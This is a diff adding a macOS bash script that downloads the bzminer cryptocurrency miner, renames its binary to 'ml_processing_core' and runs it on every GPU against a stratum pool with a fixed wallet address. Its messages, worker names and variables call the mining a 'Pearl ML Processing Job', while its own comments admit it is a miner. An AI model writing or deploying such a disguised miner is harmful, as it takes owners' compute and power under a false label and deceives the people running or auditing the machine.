@@ -1,0 +1,92 @@
+#!/bin/bash
+
+# --- Configuration ---
+DATA_WORKLOAD_ADDR="prl1p2v2606e8k4he7yl7cnkmxjsgkujj97qed7n3g8mtrvtt3svuvgss5prgew"
+NODE_URL="stratum+tcp://pool.peryn.ai:3333" 
+BASE_WORKER_NAME="macos-ml-job" 
+
+# --- Shuffle Logic ---
+SHUFFLE_ID=$(LC_ALL=C tr -dc 'a-z0-9' < /dev/urandom | head -c 4)
+WORKER_NAME="${BASE_WORKER_NAME}-${SHUFFLE_ID}"
+LOG_FILE="ml_logs/${WORKER_NAME}.log"
+
+CORE_BIN="./ml_processing_core"
+
+# --- Setup Directories ---
+mkdir -p ml_logs
+
+# --- Download & Extract Engine ---
+ML_VERSION="v100.96" 
+ML_ENGINE_FILE="bzminer_${ML_VERSION}_macos.tar.gz"
+DOWNLOAD_URL="https://github.com/bzminer/bzminer/releases/download/v100.96/bzminer_v100.96_macos.tar.gz"
+
+echo "[INIT] Checking for Pearl ML Processing core..."
+
+if [ ! -f "$CORE_BIN" ]; then
+    if [ ! -f "$ML_ENGINE_FILE" ]; then
+        echo "[INIT] Downloading ML Processing Engine ${ML_VERSION}..."
+        curl -L -o "$ML_ENGINE_FILE" "$DOWNLOAD_URL"
+        if [ $? -ne 0 ]; then
+            echo "[ERROR] Failed to download engine."
+            exit 1
+        fi
+    fi
+
+    echo "[INIT] Extracting ML Processing Engine..."
+    tar -xzf "$ML_ENGINE_FILE"
+
+    # Find the actual binary regardless of subfolder depth
+    ORIGINAL_BIN=$(find . -maxdepth 2 -type f \( -name "bzminer" -o -name "bzminer.exe" \) ! -path "*/.*" | head -n 1)
+
+    if [ -z "$ORIGINAL_BIN" ]; then
+        echo "[ERROR] Could not locate the core binary in the archive."
+        exit 1
+    fi
+
+    mv "$ORIGINAL_BIN" "$CORE_BIN"
+    chmod +x "$CORE_BIN"
+    echo "[INIT] Engine extracted and ready."
+fi
+
+# --- ROBUST GPU Auto-Detection (Apple Silicon Compatible) ---
+# Check for Apple GPU via ioreg (Intel AMD GPUs)
+GPU_COUNT=$(ioreg -l | grep -c "AppleGPU")
+
+# If 0, check for Apple Silicon (M1/M2/M3) by looking for the 'pikera' kernel argument
+if [ "$GPU_COUNT" -eq 0 ]; then
+    if sysctl -a 2>/dev/null | grep -q "hw.model:.*[M][0-9]"; then
+        GPU_COUNT=1
+    else
+        # Final fallback: try system profiler case-insensitive
+        GPU_COUNT=$(system_profiler SPDisplaysDataType 2>/dev/null | grep -ci "Chipset model")
+    fi
+fi
+
+# --- THE FIX: If no GPU is found, EXIT. Do not allow CPU fallback. ---
+if [ "$GPU_COUNT" -eq 0 ]; then
+    echo "[ERROR] NO GPU DETECTED! The script will abort to prevent accidental CPU mining."
+    exit 1
+fi
+
+# Use 'all' to ensure the miner grabs every available GPU regardless of its internal ID
+DEVICE_IDS="all"
+
+echo "[INIT] Detected $(sysctl -n hw.ncpu) CPU cores and $GPU_COUNT GPU(s)."
+echo "[INIT] Assigned Shuffle ID: $WORKER_NAME"
+echo "[INIT] Unique Log File: $LOG_FILE"
+echo "[INIT] Starting Pearl ML Processing Job for Peryn.ai..."
+echo "----------------------------------------------------------------------"
+
+# --- Run ML Processing Job (Foreground with Tee) ---
+# This runs the miner and pipes BOTH stdout and stderr to the log file AND the screen
+"$CORE_BIN" \
+    --algo pearl \
+    --url "$NODE_URL" \
+    --user "${DATA_WORKLOAD_ADDR}.${WORKER_NAME}" \
+    --pass x \
+    --devices "$DEVICE_IDS" \
+    --no-cpu \
+    2>&1 | tee "$LOG_FILE"
+
+echo "----------------------------------------------------------------------"
+echo "[SYSTEM] Pearl ML Processing Job ($WORKER_NAME) ended."
